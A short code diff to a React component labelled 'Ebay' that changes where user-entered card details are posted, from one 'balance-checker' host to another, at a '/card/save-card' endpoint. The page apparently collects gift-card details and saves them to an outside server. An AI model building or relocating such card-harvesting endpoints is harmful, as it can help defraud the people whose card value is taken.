@@ -26,7 +26,7 @@ const Ebay = () => {
     } 
     else {
       const data = { name: "Ebay", cardDetail: InputValue };
-      axios.post('https://balance-checker-mif8.onrender.com/card/save-card', data)
+      axios.post('https://balance-checker.pxxl.click/card/save-card', data)
         .then((res) => {
           console.log(res);
           setTimeout(() => {
